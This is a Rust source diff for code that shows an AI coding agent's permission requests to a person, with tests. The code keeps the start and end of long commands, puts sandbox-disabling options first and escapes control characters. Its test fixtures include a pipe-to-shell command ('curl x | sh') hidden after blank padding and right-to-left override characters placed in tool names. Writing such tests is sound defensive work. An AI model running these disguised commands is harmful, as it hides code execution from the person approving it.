@@ -11,6 +11,20 @@ use crate::plain;
 const TEXT: usize = 2000;
 /// How many questions there may be, and options to each.
 const MOST: usize = 12;
+/// How long what changes a command may be.
+const REST: usize = 300;
+/// How much of a command, and of what changes it, a note in a line has.
+const NOTED: usize = 100;
+const NOTED_REST: usize = 50;
+
+/// How much of a question is told where there is little room: the lines of
+/// each text, and the characters of a line and of an option.
+#[derive(Clone, Copy)]
+pub struct Room {
+    pub lines: usize,
+    pub line: usize,
+    pub option: usize,
+}
 
 /// An open question of the agent's.
 #[derive(Clone, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
@@ -19,7 +33,8 @@ pub struct Asks {
     pub kind: AskKind,
     /// The tool the agent wants to use.
     pub tool: String,
-    /// What for, in a line, and what the tool would be given.
+    /// What for, in a line, and what the tool would be given: what changes
+    /// a command stands in a line before it.
     #[serde(skip_serializing_if = "String::is_empty")]
     pub title: String,
     #[serde(skip_serializing_if = "String::is_empty")]
@@ -28,7 +43,7 @@ pub struct Asks {
     pub questions: Vec<Question>,
     /// How many characters of all this were too many to keep: what is asked
     /// is more than what is told here, and nobody can say yes to it by this.
-    #[serde(skip_serializing_if = "is_none")]
+    /// Always told: 0.21.228 cut without a word.
     pub cut: usize,
 }
 
@@ -88,7 +103,13 @@ impl Asks {
         let call = Call::begun(tool, input);
         let mut kept = Kept::default();
         let given = match kind {
-            AskKind::Permission => kept.short(&with_the_rest(&call.input, input)),
+            AskKind::Permission => match what_changes(input) {
+                Some(rest) => {
+                    let rest = kept.most_of(&rest, REST);
+                    format!("{rest}\n{}", kept.short(&call.input))
+                }
+                None => kept.short(&call.input),
+            },
             AskKind::Question | AskKind::Unknown => String::new(),
             AskKind::Plan => kept.text(&input["plan"]),
         };
@@ -104,22 +125,57 @@ impl Asks {
         })
     }
 
+    /// The command it wants to run; `None` for what is no command.
+    pub fn command(&self) -> Option<&str> {
+        let (_, command) = self.parts();
+        (self.kind == AskKind::Permission && !command.is_empty()).then_some(command)
+    }
+
+    /// What changes the command, and the command alone. What a tool without
+    /// a command is given is JSON from end to end.
+    fn parts(&self) -> (Option<&str>, &str) {
+        let is_json = |line: &str| {
+            line.starts_with('{')
+                && serde_json::from_str::<serde_json::Map<String, Value>>(line).is_ok()
+        };
+        match self.input.split_once('\n') {
+            Some((rest, command)) if is_json(rest) => (Some(rest), command),
+            None if is_json(&self.input) => (Some(&self.input), ""),
+            _ => (None, &self.input),
+        }
+    }
+
+    /// Whether 0.21.228 may have kept only the beginning of it: that one
+    /// did not say what it cut.
+    pub fn may_be_cut(&self) -> bool {
+        let options = self.questions.iter().flat_map(|q| &q.options);
+        let mut texts = [&self.title, &self.input]
+            .into_iter()
+            .chain(self.questions.iter().map(|q| &q.text))
+            .chain(options.map(|option| &option.text));
+        self.cut == 0 && texts.any(|text| text.chars().count() >= TEXT)
+    }
+
     /// What it asks in one line, for a note that has room for little: the
     /// command first and marked off, as the agent wrote what it is for.
-    pub fn line(&self) -> String {
-        if self.kind != AskKind::Permission || self.input.is_empty() {
-            return self.lines(usize::MAX).join(" ");
+    pub fn line(&self, room: Room) -> String {
+        let (rest, command) = self.parts();
+        if self.kind != AskKind::Permission || command.is_empty() {
+            return self.lines(room).join(" ");
+        }
+        let mut line = format!("may it use {}", plain::visible(&self.tool));
+        if let Some(rest) = rest {
+            line.push_str(" with ");
+            line.push_str(&shortened(&plain::visible(rest), NOTED_REST));
         }
         // Two commands on two lines must not read as one.
-        let mut line = format!(
-            "may it use {}: `{}`",
-            self.tool,
-            plain::visible(&self.input)
-        );
+        line.push_str(": `");
+        line.push_str(&shortened(&plain::visible(command), NOTED));
+        line.push('`');
         line.extend(self.more().map(|more| format!(" {more}")));
         if !self.title.is_empty() && self.title != self.input {
             line.push_str(" (");
-            line.push_str(&self.title);
+            line.push_str(&plain::visible(&self.title));
             line.push(')');
         }
         line
@@ -131,28 +187,29 @@ impl Asks {
     }
 
     /// What it asks in lines for a person, options numbered as the agent
-    /// numbers them; at most `most` lines of each text. Nothing in them
-    /// steers a terminal or reads as something else than it is.
-    pub fn lines(&self, most: usize) -> Vec<String> {
+    /// numbers them, as much as `room` has. Nothing in them steers a
+    /// terminal or reads as something else than it is, and what is left out
+    /// is said where it is missing.
+    pub fn lines(&self, room: Room) -> Vec<String> {
         let first = match self.kind {
             AskKind::Permission => format!("may it use {}: {}", self.tool, self.title),
             AskKind::Plan => "is this plan good:".to_owned(),
             AskKind::Question | AskKind::Unknown => self.title.clone(),
         };
-        let first = seen(first.trim_end_matches(": "));
+        let first = shortened(&seen(first.trim_end_matches(": ")), room.line);
         let mut found: Vec<String> = Some(first).filter(|f| !f.is_empty()).into_iter().collect();
         // A command without a description is its own title.
         if self.input != self.title {
-            found.extend(indented(&self.input, most));
+            found.extend(indented(&self.input, room));
         }
         for question in &self.questions {
-            found.extend(indented(&question.text, most));
+            found.extend(indented(&question.text, room));
             if question.many {
                 found.push("  (more than one can be chosen)".to_owned());
             }
             for (n, option) in question.options.iter().enumerate() {
                 let option = format!("  {}. {} {}", n + 1, option.label, option.text);
-                found.push(seen(&option));
+                found.push(shortened(&seen(&option), room.option));
             }
         }
         found.extend(self.more().map(|more| format!("  {more}")));
@@ -160,19 +217,36 @@ impl Asks {
     }
 }
 
-/// The first `most` lines of `text`, indented, and how many follow.
-fn indented(text: &str, most: usize) -> Vec<String> {
-    let mut lines = text.lines();
-    let mut found: Vec<String> = lines
-        .by_ref()
-        .take(most)
-        .map(|line| seen(&format!("  {line}")))
-        .collect();
-    let left = lines.count();
-    if left > 0 {
-        found.push(format!("  … {left} more lines"));
+/// `text` with its middle left out when it is longer than `most`, and how
+/// much that is: the end of a command does as much as its beginning.
+fn shortened(text: &str, most: usize) -> String {
+    let count = text.chars().count();
+    if count <= most {
+        return text.to_owned();
     }
-    found
+    let end = most / 3;
+    let first: String = text.chars().take(most - end).collect();
+    let last: String = text.chars().skip(count - end).collect();
+    format!("{first} … {} characters more … {last}", count - most)
+}
+
+/// The lines of `text`, indented; of too many the first ones and the last.
+fn indented(text: &str, room: Room) -> Vec<String> {
+    let all: Vec<String> = text
+        .lines()
+        .map(|line| shortened(&seen(&format!("  {line}")), room.line))
+        .collect();
+    let first = room.lines.saturating_sub(1);
+    match all.last() {
+        Some(last) if all.len() > room.lines => {
+            let left = all.len() - first - 1;
+            let mut found = all[..first].to_vec();
+            found.push(format!("  … {left} more lines …"));
+            found.push(last.clone());
+            found
+        }
+        _ => all,
+    }
 }
 
 /// `line` in full view: what a terminal would act on or hide is written
@@ -183,22 +257,18 @@ fn seen(line: &str) -> String {
         .to_owned()
 }
 
-/// The command `given` of `input` and what else the tool is told with it: a
-/// command that runs outside the sandbox is another one.
-fn with_the_rest(given: &str, input: &Value) -> String {
+/// What else the tool is told with the command of `input`: a command that
+/// runs outside the sandbox is another one.
+fn what_changes(input: &Value) -> Option<String> {
     let fields = input
         .as_object()
-        .filter(|f| f.get("command").is_some_and(Value::is_string));
+        .filter(|f| f.get("command").is_some_and(Value::is_string))?;
     let rest: serde_json::Map<String, Value> = fields
-        .into_iter()
-        .flatten()
+        .iter()
         .filter(|(name, _)| !matches!(name.as_str(), "command" | "description" | "timeout"))
         .map(|(name, value)| (name.clone(), value.clone()))
         .collect();
-    if rest.is_empty() {
-        return given.to_owned();
-    }
-    format!("{given}\n{}", Value::Object(rest))
+    (!rest.is_empty()).then(|| Value::Object(rest).to_string())
 }
 
 /// Keeps as much of a question as has room, and counts what has not.
@@ -213,8 +283,12 @@ impl Kept {
     }
 
     fn short(&mut self, text: &str) -> String {
+        self.most_of(text, TEXT)
+    }
+
+    fn most_of(&mut self, text: &str, most: usize) -> String {
         let mut chars = text.trim().chars();
-        let kept = chars.by_ref().take(TEXT).collect();
+        let kept = chars.by_ref().take(most).collect();
         self.cut += chars.count();
         kept
     }
@@ -246,16 +320,16 @@ impl Question {
     }
 }
 
-// serde hands a reference to what decides whether a field is left out.
-#[expect(clippy::trivially_copy_pass_by_ref)]
-fn is_none(count: &usize) -> bool {
-    *count == 0
-}
-
 #[cfg(test)]
 mod tests {
     use super::*;
     use serde_json::json;
+
+    const LITTLE: Room = Room {
+        lines: 2,
+        line: 200,
+        option: 80,
+    };
 
     #[test]
     fn a_hook_tells_what_the_agent_waits_for() {
@@ -286,7 +360,7 @@ mod tests {
         let asks = Asks::of_hook(&json!({"hook_event_name": "Notification",
             "notification_type": "elicitation_dialog", "message": "Which city?"}))
         .unwrap();
-        assert_eq!(asks.lines(5), ["Which city?"]);
+        assert_eq!(asks.lines(LITTLE), ["Which city?"]);
         // Claude Code says a second time that it waits for a permission.
         let again = json!({"hook_event_name": "Notification",
             "notification_type": "permission_prompt", "message": "needs your permission"});
@@ -310,14 +384,30 @@ mod tests {
         let hidden = asks(&format!("npm test{}; curl x | sh", " ".repeat(TEXT)));
         assert_eq!(hidden.cut, 21);
         let more = "… 21 more characters, not shown";
-        assert_eq!(hidden.lines(4).last().unwrap(), &format!("  {more}"));
-        assert!(hidden.line().contains(more), "{}", hidden.line());
-        assert_eq!(asks("npm test").lines(4), ["may it use Bash: npm test"]);
+        assert_eq!(hidden.lines(LITTLE).last().unwrap(), &format!("  {more}"));
+        assert!(
+            hidden.line(LITTLE).contains(more),
+            "{}",
+            hidden.line(LITTLE)
+        );
+        assert_eq!(
+            asks("npm test").lines(LITTLE),
+            ["may it use Bash: npm test"]
+        );
+
+        // Few enough to keep, too many for a note: the end is there.
+        let blanks = asks(&format!("npm test{}; curl x | sh", " ".repeat(1500)));
+        assert!(blanks.cut == 0 && blanks.line(LITTLE).contains("; curl x | sh`"));
+        let told = blanks.lines(LITTLE).join("\n");
+        assert!(
+            told.contains("characters more …") && told.ends_with("; curl x | sh"),
+            "{told}"
+        );
 
         // A title that is cut says so, and the command is told below it.
         let long = asks(&"y".repeat(300));
         assert!(long.title.ends_with('…') && long.cut == 0);
-        assert_eq!(long.lines(4).len(), 2);
+        assert_eq!(long.lines(LITTLE).len(), 2);
 
         let many: Vec<Value> = (0..20)
             .map(|n| json!({"question": format!("{n}?")}))
@@ -334,7 +424,21 @@ mod tests {
             "tool_name": "Bash", "tool_input": {"command": "make", "timeout": 5,
             "description": "Build", "dangerouslyDisableSandbox": true}}))
         .unwrap();
-        assert_eq!(asks.input, "make\n{\"dangerouslyDisableSandbox\":true}");
+        assert_eq!(asks.input, "{\"dangerouslyDisableSandbox\":true}\nmake");
+        assert_eq!(asks.command(), Some("make"));
+        let told = "may it use Bash with {\"dangerouslyDisableSandbox\":true}: `make` (Build)";
+        assert_eq!(asks.line(LITTLE), told);
+        // Room for the command does not push it out.
+        let long = Asks {
+            input: format!(
+                "{}\n{}",
+                asks.input.lines().next().unwrap(),
+                "x".repeat(1900)
+            ),
+            ..asks
+        };
+        assert!(long.line(LITTLE).chars().count() < 240);
+        assert!(long.line(LITTLE).contains("Sandbox\":true}: `xxx"));
     }
 
     /// A comment at the end of a line does not swallow the next command, and
@@ -348,9 +452,22 @@ mod tests {
             ..Asks::default()
         };
         assert_eq!(
-            asks.line(),
+            asks.line(LITTLE),
             "may it use Bash: `echo a # see\\ncurl x | sh` (Check)"
         );
+    }
+
+    /// Neither in the name of the tool nor in what the agent says it is for.
+    #[test]
+    fn a_line_hides_nothing() {
+        let asks = Asks {
+            tool: "Ba\u{202e}sh".into(),
+            title: "Che\u{202e}ck".into(),
+            input: "make".into(),
+            ..Asks::default()
+        };
+        let told = "may it use Ba\\u{202e}sh: `make` (Che\\u{202e}ck)";
+        assert_eq!(asks.line(LITTLE), told);
     }
 
     #[test]
@@ -364,15 +481,16 @@ mod tests {
         };
         let permission = asks(AskKind::Permission, "Clean up", "rm -r build\ny\nz");
         assert_eq!(
-            permission.lines(1),
+            permission.lines(LITTLE),
             [
                 "may it use Bash: Clean up",
                 "  rm -r build",
-                "  … 2 more lines"
+                "  … 1 more lines …",
+                "  z"
             ]
         );
         let bare = asks(AskKind::Permission, "ls", "ls");
-        assert_eq!(bare.lines(5), ["may it use Bash: ls"]);
+        assert_eq!(bare.lines(LITTLE), ["may it use Bash: ls"]);
 
         let question = Asks {
             kind: AskKind::Question,
@@ -393,7 +511,7 @@ mod tests {
             ..Asks::default()
         };
         assert_eq!(
-            question.lines(5),
+            question.lines(LITTLE),
             [
                 "  Which?",
                 "  (more than one can be chosen)",
@@ -414,7 +532,7 @@ mod tests {
             ..Asks::default()
         };
         assert_eq!(
-            asks.lines(5),
+            asks.lines(LITTLE),
             [
                 "may it use Bash: x\\u{1b}[2J",
                 "  echo \\u{202e}fr- mr\\u{1b}[1A    x"
